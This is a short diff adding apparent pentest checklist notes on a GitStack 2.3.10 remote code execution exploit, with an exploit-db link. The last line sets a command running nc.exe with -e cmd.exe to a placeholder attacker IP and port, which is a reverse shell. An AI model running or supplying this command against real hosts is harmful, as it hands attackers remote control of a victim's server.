@@ -1,0 +1,4 @@
+- GitStack 2.3.10 - Remote Code Execution (RCE)
+	- [ ] https://www.exploit-db.com/exploits/43777
+	- [ ] `Change the value of IP and command variable.`
+	- [ ] `command = "C:/GitStack/gitphp/nc.exe <Attacker-IP> <Port> -e cmd.exe"`
